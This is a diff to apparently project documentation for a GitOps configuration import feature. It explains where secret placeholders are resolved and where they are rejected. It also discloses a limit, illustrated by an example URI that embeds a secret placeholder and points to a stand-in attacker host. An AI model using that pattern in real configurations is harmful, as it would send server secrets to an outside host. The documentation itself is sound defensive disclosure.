@@ -282,6 +282,20 @@ deploy/prod
 Secrets are never written. Each one becomes a placeholder such as
 `ICEAGE_SECRET_ROUTE_ROUTE_WAREHOUSE_SECRET_ACCESS_KEY`. Private signing keys stay on the machine.
 
+On import, `${ICEAGE_SECRET_*}` placeholders are resolved from the server's environment only in
+secret fields: `credentials_json`, `auth_config_json`, a webhook `secret`, and secret-named keys
+(`password`, `token`, `secret_access_key` and so on) in `config_json`. In `config_json` a
+placeholder is also accepted where export would have put one inside a string: a connection-URI
+password (`postgres://user:${...}@host`), a `Bearer` token, or a whole value that was a personal
+access token or `whsec_` secret. A placeholder anywhere else, such as a route `endpoint` path or
+query, a host name or a webhook `url`, fails the plan and the import with the field path, and
+nothing is written.
+
+Limit: a URI password position is accepted whatever the host, so a bundle can still write
+`https://evil:${ICEAGE_SECRET_X}@attacker/` into a `config_json` field. An importing Admin can
+already place a placeholder in `credentials_json`, so the Admin role on `/api/gitops/import`, not
+this check, is the protection against exfiltration by an Admin.
+
 To restore into an empty instance, check out the branch and import it:
 
 ```bash
